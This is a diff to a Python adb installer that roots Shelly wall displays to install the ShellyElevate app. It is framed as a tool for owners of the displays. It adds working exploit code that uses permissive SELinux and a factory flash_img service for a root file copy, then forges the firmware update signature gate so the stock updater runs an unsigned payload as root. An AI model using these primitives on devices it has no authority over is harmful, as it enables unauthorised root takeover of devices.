@@ -4,9 +4,12 @@ installs ShellyElevate over adb. picks the install method from the device itself
 
   gen1 (legacy MT6580 userdebug, Stargate/Atlantis): adb root works so the apk goes straight
         into /system/priv-app, same as tools/install-privapp.sh
-  gen2 (modern production user builds, X2/XL/U1/X2i/X1i/D1): adb root is refused. root comes
-        from the stock firmware update path (a TOCTOU swap, see issues #85 and #117). the app is
-        then installed with pm. making it the device owner is optional (--device-owner)
+  gen2 (modern production user builds, X2/XL/U1/X2i/X1i/D1): adb root is refused. root comes from the
+        stock firmware update path. the primary route is the forge delivery (permissive selinux + a
+        flash_img root dd that forges the update signature gate, no signed zip needed, see issues #136 #16).
+        when the forge primitive is missing a runtime probe falls back to the old TOCTOU swap (issues #85
+        #117), which still needs a signed zip. the app is then installed with pm. making it the device
+        owner is optional (--device-owner)
 
 this roots real devices and has no warranty. use it only on displays you own. it is still unofficial and has not been tested on
 every model. a display that no longer boots can only be recovered by wiping it (fastboot -w)
@@ -38,8 +41,10 @@ the official zip:
     to get. copy it from the display while it downloads an update, or see issue #117 and the root
     guides linked there for where to find it
 
-the gen2 route needs stargate running and not hidden (pm unhide cloud.shelly.stargate). the most
-reliable moment is right after a reboot. if a run fails reboot the display before the next try
+the official zip is only needed for the TOCTOU fallback. the primary forge route forges the signature
+gate so it needs no signed zip. the watcher fallback needs stargate running and not hidden
+(pm unhide cloud.shelly.stargate). the most reliable moment for either route is right after a reboot.
+if a run fails reboot the display before the next try
 
 device owner on gen2 is set by editing /data/system/device_owner_2.xml (and the unused
 device_admins.xml when it names stargate) as root and locking them with chattr +i so the stargate.rc
@@ -92,6 +97,36 @@ POLICY_FILE = "/data/system/device_policies.xml"
 OWNER_FILES = SWAP_FILES + (POLICY_FILE, "/data/system/users/0/device_policies.xml")
 RECEIVER_CLASS = b"ShellyDeviceAdminReceiver"
 
+# the forge delivery (primary gen2 route). the modern firmware (2.8.x) copies the update zip to a root only
+# dir and verifies a fixed path before the old TOCTOU swap can land, so the watcher delivery fails there
+# (issues #136 app, #16 integration). the forge delivery gets root without a signed zip using two read only
+# facts of the rk3326 user build, both confirmed on hardware:
+#   - selinux is PERMISSIVE: a denied setprop/ctl.start is logged but still runs
+#   - the rockchip factory service flash_img runs /vendor/bin/flash_img.sh as root, which is just
+#       dd if=$(getprop vendor.flash_if_path) of=$(getprop vendor.flash_of_path)
+# ctl.start flash_img re-runs it, giving an arbitrary root file copy (PRIMITIVE 1). with it we forge
+# /cache/.update_verified to "1" so the stock updater (check_stargate_update.sh, run as root by init on
+# cloud.shelly.update_arrived) sources our updater-script as root (PRIMITIVE 2). the 2.8.x ODM script has
+# only that one whole file gate; the older 2.6.0 script also diffs an otacert, which our zip passes by omitting
+# META-INF/com/android/otacert. do NOT use core_pattern/modprobe (usermodehelper is
+# dead on this kernel). PRIMITIVE 1 and PRIMITIVE 2 are HARDWARE VERIFIED on X2i (Jenna) and X1i (Cally);
+# the reused owner swap payload was NOT re-verified through this delivery and still needs a hardware test
+FORGE_SCRIPT = "/vendor/bin/flash_img.sh"
+FORGE_SERVICE = "flash_img"
+FORGE_IF_PROP = "vendor.flash_if_path"
+FORGE_OF_PROP = "vendor.flash_of_path"
+FORGE_INIT_DIRS = "/vendor/etc/init"
+STOCK_UPDATER = "/system/bin/check_stargate_update.sh"
+# init runs the stock updater as root on this property, with the zip path as its value
+UPDATE_TRIGGER_PROP = "cloud.shelly.update_arrived"
+# a root only dir both the 2.8.x fixed path script and the 2.6.0 realpath script read the zip from
+UPDATE_ZIP = "/data/ota_package/update.zip"
+# the whole file signature gate (gate B): the stock script waits for this file to hold "1"
+VERIFIED_FILE = "/cache/.update_verified"
+# the stock updater log, root only, path differs by firmware (2.8.x first, 2.6.0 second). read with PRIMITIVE 1
+STOCK_LOGS = ("/data/stargate_update/log/update_log", "/cache/update_log")
+FORGE_DD_SETTLE = 1.0    # the oneshot dd service takes about a second to run
+
 
 def die(msg):
     print("error: " + msg, file=sys.stderr)
@@ -107,9 +142,11 @@ def warn(msg):
 
 
 # where a run is so a ctrl+c or an adb error can tell the user what is safe to do
-#   idle     nothing on the display waits on this run
-#   armed    the zips and the watcher are on the display and the trigger may be set
-#   rooted   the swap happened and the payload runs as root
+#   idle         nothing on the display waits on this run
+#   armed        (watcher) the zips and the watcher are on the display and the trigger may be set
+#   rooted       (watcher) the swap happened and the payload runs as root
+#   forge-armed  (forge) stargate is hidden and the stock updater may have been triggered
+#   forge-rooted (forge) the forged verify passed and the payload runs as root
 STATE = {"phase": "idle", "adb": None}
 
 
@@ -787,6 +824,162 @@ def run_root_payload(adb, official_zip, manifest, mode, set_owner=False):
     return payload_log
 
 
+# ----------------------------------------------------------------------------- gen2 root delivery (forge)
+
+def root_dd(adb, src, dst, settle=FORGE_DD_SETTLE):
+    """copies src to dst as root via the flash_img factory service (PRIMITIVE 1). fire and settle since the
+    oneshot runs asynchronously, the caller confirms the result. selinux is permissive so the denied
+    ctl.start still starts the service"""
+    adb.sh("setprop %s %s; setprop %s %s; setprop ctl.start %s"
+           % (FORGE_IF_PROP, src, FORGE_OF_PROP, dst, FORGE_SERVICE))
+    time.sleep(settle)
+
+
+def root_read(adb, path):
+    """reads a root only file by root dd-ing it into a shell owned 0666 file then cat-ing that. '' when
+    missing. the dst keeps its shell ownership because dd writes into the pre created file"""
+    dst = "%s/se_forge_read" % TMP
+    adb.sh(": > %s && chmod 666 %s" % (dst, dst))
+    root_dd(adb, path, dst)
+    return adb.sh("cat %s 2>/dev/null" % dst)
+
+
+def forge_self_test(adb):
+    """proves PRIMITIVE 1 really copies a file through the service: round trip a known marker and read it back.
+    this is what actually gates the forge path on models that were never tested (e.g. the XL)"""
+    mark = "SE_FORGE_%d" % int(time.time())
+    src = "%s/se_forge_src" % TMP
+    dst = "%s/se_forge_dst" % TMP
+    adb.sh("printf %s > %s" % (mark, src))
+    adb.sh(": > %s && chmod 666 %s" % (dst, dst))
+    root_dd(adb, src, dst)
+    got = adb.sh("cat %s 2>/dev/null" % dst).strip()
+    adb.sh("rm -f %s %s" % (src, dst))
+    return got == mark
+
+
+def probe_forge(adb):
+    """True when the forge delivery is usable, else False so the caller falls back to the watcher delivery.
+    the selection rules: selinux permissive, the flash_img root dd primitive present and self testing ok, and
+    the stock updater present for the root command exec. only hardware verified on X2i/X1i so the self test is
+    what keeps it safe on untested models like the XL (Blake), where command exec almost certainly works but
+    the flash_img primitive is the one unknown"""
+    if adb.sh("getenforce").strip().lower() != "permissive":
+        log("forge probe: selinux is not permissive, using the watcher fallback")
+        return False
+    if adb.sh("[ -f %s ] && echo yes || echo no" % FORGE_SCRIPT) != "yes":
+        log("forge probe: %s is not present, using the watcher fallback" % FORGE_SCRIPT)
+        return False
+    reads_props = adb.sh("grep -q %s %s && echo yes || echo no" % (FORGE_IF_PROP, FORGE_SCRIPT)) == "yes"
+    service = adb.sh("grep -rsl 'service %s' %s 2>/dev/null" % (FORGE_SERVICE, FORGE_INIT_DIRS)).strip()
+    if not (reads_props and service):
+        log("forge probe: the flash_img service or its vendor.flash_*_path reads are missing, watcher fallback")
+        return False
+    if adb.sh("[ -f %s ] && echo yes || echo no" % STOCK_UPDATER) != "yes":
+        log("forge probe: %s is not present so nothing drives the root command exec, watcher fallback" % STOCK_UPDATER)
+        return False
+    if not forge_self_test(adb):
+        log("forge probe: the root dd self test did not land, using the watcher fallback")
+        return False
+    log("forge probe: permissive selinux, a working flash_img root dd and the stock updater, using the forge delivery")
+    return True
+
+
+def forge_stock_log(adb):
+    """the stock updater log, read as root since it is root only. tries each known path, first non empty wins"""
+    for path in STOCK_LOGS:
+        text = root_read(adb, path)
+        if text.strip():
+            return text
+    return ""
+
+
+def forge_cleanup(adb):
+    """best effort undo of the forge delivery, safe to call more than once. leaves se_payload.log for the user"""
+    adb.sh("setprop %s ''" % UPDATE_TRIGGER_PROP)
+    adb.sh("setprop %s ''; setprop %s ''" % (FORGE_IF_PROP, FORGE_OF_PROP))
+    adb.sh("pm unhide %s 2>/dev/null" % STOCK)
+    adb.sh("rm -f %s/payload.zip %s/se_one %s/se_forge_read %s/se_forge_src %s/se_forge_dst" % ((TMP,) * 5))
+
+
+def run_root_payload_forge(adb, manifest, mode, set_owner=False):
+    """the PRIMARY gen2 delivery (new). forges the update signature gate so the stock updater sources our
+    payload as root, no genuine firmware zip needed. returns the payload log and never reboots. mirrors the
+    contract of run_root_payload (the watcher fallback) so the gen2 callers parse the result the same way.
+
+    PRIMITIVE 1 (root dd) and PRIMITIVE 2 (root command exec via the forge) are HARDWARE VERIFIED on X2i.
+    the reused owner swap payload was NOT re-verified through this delivery, so device owner on the forge
+    path still needs a hardware test"""
+    if stock_script_running(adb):
+        die("an earlier update check is still running on the display. reboot it and try again")
+
+    work = tempfile.mkdtemp(prefix="se-gen2-")
+    payload = os.path.join(work, "payload.zip")
+    # same updater-script body as the watcher path. the 2.8.x script verifies only the whole file gate we forge
+    # below; build_payload still omits META-INF/com/android/otacert so the older 2.6.0 cert diff passes too, and
+    # keeps the manifest space formatted since the 2.6.0 script echoes it unquoted into jq (brace expansion)
+    build_payload(manifest, payload, mode, set_owner)
+
+    log("pushing the payload")
+    adb.sh("rm -f %s/se_payload.log %s/se_one %s/se_forge_* %s/se_probe_*" % ((TMP,) * 4))
+    adb.push(payload, TMP + "/payload.zip")
+
+    # from here the display needs cleanup (unhide, cleared trigger) on any exit
+    STATE["phase"] = "forge-armed"
+    # hide stargate so its real verifier cannot race our forged /cache/.update_verified with a "0"
+    adb.sh("pm hide %s" % STOCK)
+    if ("package:%s" % STOCK) in adb.sh("pm list packages %s" % STOCK):
+        warn("could not hide %s, its verifier may race the forged verify file. if the run fails reboot and retry"
+             % STOCK)
+    # PRIMITIVE 1: put our payload zip into the root only dir the stock updater reads from
+    root_dd(adb, TMP + "/payload.zip", UPDATE_ZIP)
+
+    log("triggering the stock updater and forging the signature gate (up to %ds)" % ROOT_TIMEOUT)
+    adb.sh("printf 1 > %s/se_one" % TMP)
+    # init runs check_stargate_update.sh as root on this property
+    adb.sh("setprop %s %s" % (UPDATE_TRIGGER_PROP, UPDATE_ZIP))
+
+    def payload_has(marker):
+        text = adb.sh("cat %s/se_payload.log 2>/dev/null" % TMP)
+        return text if marker in text else ""
+
+    # PRIMITIVE 2: forge /cache/.update_verified to "1" on every poll until the payload runs as root. hiding
+    # stargate above makes this deterministic: each pass rewrites the file after the stock script's rm -f, so a
+    # forged "1" survives into the stock verify loop however late that loop opens. keep forging for the whole
+    # wait (the stock side gives its own verify 300s) instead of stopping early and letting a late loop miss it
+    started = ""
+    forge_deadline = time.time() + ROOT_TIMEOUT
+    while True:
+        root_dd(adb, TMP + "/se_one", VERIFIED_FILE)
+        started = payload_has("uid=0")
+        if started or time.time() >= forge_deadline:
+            break
+    if not started:
+        STATE["phase"] = "idle"
+        stock = forge_stock_log(adb)
+        forge_cleanup(adb)
+        if stock:
+            print(stock, file=sys.stderr)
+        die("the stock updater never ran our payload as root (forge gate refused, log above if any). stargate "
+            "was unhidden and the trigger cleared so nothing was installed. reboot the display and try again")
+
+    STATE["phase"] = "forge-rooted"
+    log("root confirmed, waiting for the payload to finish (up to %ds)" % PAYLOAD_TIMEOUT)
+    payload_log = (wait_for("the payload to finish", PAYLOAD_TIMEOUT, lambda: payload_has("payload done"), poll=2)
+                   or adb.sh("cat %s/se_payload.log 2>/dev/null" % TMP))
+    print(payload_log)
+    stock = forge_stock_log(adb)
+    if stock.strip():
+        log("stock updater log tail: %s" % stock.strip().splitlines()[-1])
+    if "payload done" not in payload_log:
+        die("the payload did not finish within %ds. not rebooting. see %s/se_payload.log on the display"
+            % (PAYLOAD_TIMEOUT, TMP))
+    wait_for("the stock update script to exit", 20, lambda: not stock_script_running(adb))
+    forge_cleanup(adb)
+    STATE["phase"] = "idle"
+    return payload_log
+
+
 def version_key(version):
     # "2.6.0" or "2.6.0-0c778f4b" as (2, 6, 0) so versions can be ordered. None when there is no number
     nums = re.findall(r"\d+", str(version or "").split("-")[0])
@@ -821,19 +1014,46 @@ def owner_status(adb):
     return owner, admin
 
 
+def forge_manifest(adb, inst_ver, version_override, build_id_override):
+    """the manifest.json for the forge path. it MUST be space formatted: the stock script runs
+    `echo $MANIFEST | jq` UNQUOTED and compact json like {"a":"b","c":"d"} triggers mksh brace expansion
+    which corrupts it. the default json.dumps separators keep the spaces that disable brace expansion.
+    name must be WallDisplayV2 or the stock script refuses with UPDATE_INCOMPATIBLE. version/build_id should
+    match the installed firmware since the script pins them to /cache/.last_update"""
+    ver = version_override or inst_ver
+    bid = build_id_override or detect_build_id(adb)
+    if not bid or not ver:
+        warn("could not confirm the payload manifest against the installed firmware. if the stock updater "
+             "reports UPDATE_INCOMPATIBLE pass --fw-version and --build-id (read versionName with "
+             "`adb shell dumpsys package %s | grep versionName`)" % STOCK)
+    m = {"name": FW_NAME, "version": str(ver or "0.0.0"), "build_id": str(bid or "")}
+    # default separators are (", ", ": ") -> space formatted, which the stock jq requires (see the docstring)
+    return json.dumps(m)
+
+
 def prepare_gen2(adb, official_zip, version_override, build_id_override, allow_firmware_change):
-    """checks everything that can be checked before the display is touched. returns the payload manifest"""
+    """picks the gen2 root delivery and returns (manifest, use_forge). the forge delivery (new, primary)
+    forges the signature gate so it needs no genuine firmware zip. the watcher delivery (old fallback) does,
+    with the version checks below. the forge probe runs a harmless root dd self test on the display, nothing
+    else here changes the display"""
     inst_ver = installed_version(adb)
+    if probe_forge(adb):
+        if official_zip:
+            log("the forge delivery does not need the official zip, it will be ignored")
+        manifest = forge_manifest(adb, inst_ver, version_override, build_id_override)
+        log("payload manifest (forge, space formatted): %s" % manifest)
+        return manifest, True
+    log("the forge delivery is unavailable, falling back to the watcher delivery which needs a signed zip")
     if not official_zip:
-        die("gen2 needs a genuine signed shelly firmware zip for this model. pass --official-zip <fw.zip>. "
-            "the display runs firmware %s, a zip of exactly that version is the safe choice "
-            "(see the help text for where to get it)" % (inst_ver or "unknown"))
+        die("this display needs the watcher fallback, which needs a genuine signed shelly firmware zip. pass "
+            "--official-zip <fw.zip>. the display runs firmware %s, a zip of exactly that version is the safe "
+            "choice (see the help text for where to get it)" % (inst_ver or "unknown"))
     if not os.path.isfile(official_zip):
         die("official zip not found: " + official_zip)
     if not zipfile.is_zipfile(official_zip):
         die("official zip is not a zip file: " + official_zip)
     if not stock_update_route_ready(adb):
-        die("stargate (%s) must be installed and enabled for the update root route. "
+        die("stargate (%s) must be installed and enabled for the watcher update route. "
             "if it is hidden run: adb shell pm unhide %s" % (STOCK, STOCK))
     official_raw = read_zip_manifest(official_zip)
     official_ver = parse_manifest(official_raw).get("version")
@@ -854,8 +1074,8 @@ def prepare_gen2(adb, official_zip, version_override, build_id_override, allow_f
             die(msg + ". use the zip of the installed version, or pass --allow-firmware-change to accept that")
         warn(msg)
     manifest, source = resolve_manifest(adb, official_raw, inst_ver, build_id_override, version_override)
-    log("payload manifest (%s): %s" % (source, manifest))
-    return manifest
+    log("payload manifest (watcher, %s): %s" % (source, manifest))
+    return manifest, False
 
 
 def install_gen2(adb, apk, official_zip, set_device_owner, version_override, build_id_override,
@@ -863,10 +1083,13 @@ def install_gen2(adb, apk, official_zip, set_device_owner, version_override, bui
     if set_device_owner and not apk_has_admin_receiver(apk):
         die("%s has no ShellyDeviceAdminReceiver so it cannot be the device owner. use an apk that has "
             "device owner support or leave out --device-owner" % apk)
-    manifest = prepare_gen2(adb, official_zip, version_override, build_id_override, allow_firmware_change)
+    manifest, use_forge = prepare_gen2(adb, official_zip, version_override, build_id_override, allow_firmware_change)
     sdk = int(adb.getprop("ro.build.version.sdk") or "0")
     adb.push(apk, TMP + "/ShellyElevateV2.apk")
-    payload_log = run_root_payload(adb, official_zip, manifest, "install", set_device_owner)
+    if use_forge:
+        payload_log = run_root_payload_forge(adb, manifest, "install", set_device_owner)
+    else:
+        payload_log = run_root_payload(adb, official_zip, manifest, "install", set_device_owner)
     if "pm install rc=0" not in payload_log:
         die("pm install failed as root (log above). the device owner files were not touched and the display "
             "was not rebooted. a signature mismatch with an installed ShellyElevate shows up here")
@@ -902,8 +1125,11 @@ def install_gen2(adb, apk, official_zip, set_device_owner, version_override, bui
 
 
 def probe_gen2(adb, official_zip, version_override, build_id_override, allow_firmware_change, out_dir):
-    manifest = prepare_gen2(adb, official_zip, version_override, build_id_override, allow_firmware_change)
-    run_root_payload(adb, official_zip, manifest, "probe")
+    manifest, use_forge = prepare_gen2(adb, official_zip, version_override, build_id_override, allow_firmware_change)
+    if use_forge:
+        run_root_payload_forge(adb, manifest, "probe")
+    else:
+        run_root_payload(adb, official_zip, manifest, "probe")
     os.makedirs(out_dir, exist_ok=True)
     names = [n for n in adb.sh("ls %s" % TMP).split() if n.startswith("se_probe")]
     for n in names:
@@ -917,8 +1143,11 @@ def probe_gen2(adb, official_zip, version_override, build_id_override, allow_fir
 
 
 def restore_owner_gen2(adb, official_zip, version_override, build_id_override, allow_firmware_change):
-    manifest = prepare_gen2(adb, official_zip, version_override, build_id_override, allow_firmware_change)
-    payload_log = run_root_payload(adb, official_zip, manifest, "restore")
+    manifest, use_forge = prepare_gen2(adb, official_zip, version_override, build_id_override, allow_firmware_change)
+    if use_forge:
+        payload_log = run_root_payload_forge(adb, manifest, "restore")
+    else:
+        payload_log = run_root_payload(adb, official_zip, manifest, "restore")
     if "restored" not in payload_log:
         warn("no stock copy was put back (log above). the files were only unlocked, the boot copy restores them")
     if "could not remove the active admin record" in payload_log:
@@ -957,6 +1186,17 @@ def reboot_and_wait(adb):
 def abort(why):
     """ends the run after ctrl+c or an adb error with what is safe to do now"""
     phase, adb = STATE["phase"], STATE["adb"]
+    if phase in ("forge-armed", "forge-rooted") and adb is not None:
+        try:
+            forge_cleanup(adb)
+        except (Exception, KeyboardInterrupt):
+            pass
+        if phase == "forge-rooted":
+            die(why + ". the payload runs as root on the display by itself now. the forge path installs only "
+                "our own payload, never a real firmware, but a reboot could still cut pm install short. give it "
+                "a minute, then check adb shell cat %s/se_payload.log, it ends with payload done" % TMP)
+        die(why + ". stargate was unhidden and the update trigger cleared. the forge path installs only our "
+            "own payload, never a real firmware, so it is safe to reboot the display and run this again")
     if phase == "armed" and adb is not None:
         try:
             swapped = disarm(adb)
@@ -1035,7 +1275,8 @@ def main():
     ap = argparse.ArgumentParser(description=__doc__, formatter_class=argparse.RawDescriptionHelpFormatter)
     ap.add_argument("apk", nargs="?", help="the ShellyElevate apk to install")
     ap.add_argument("--method", choices=["auto", "gen1", "gen2"], default="auto")
-    ap.add_argument("--official-zip", help="gen2: a genuine signed shelly firmware zip of the installed version")
+    ap.add_argument("--official-zip",
+                    help="gen2: genuine signed firmware zip, only the TOCTOU fallback needs it, the forge route does not")
     ap.add_argument("--serial", help="adb serial if several devices are attached")
     ap.add_argument("--device-owner", action="store_true",
                     help="gen2: also make ShellyElevate the device owner. run --probe first")
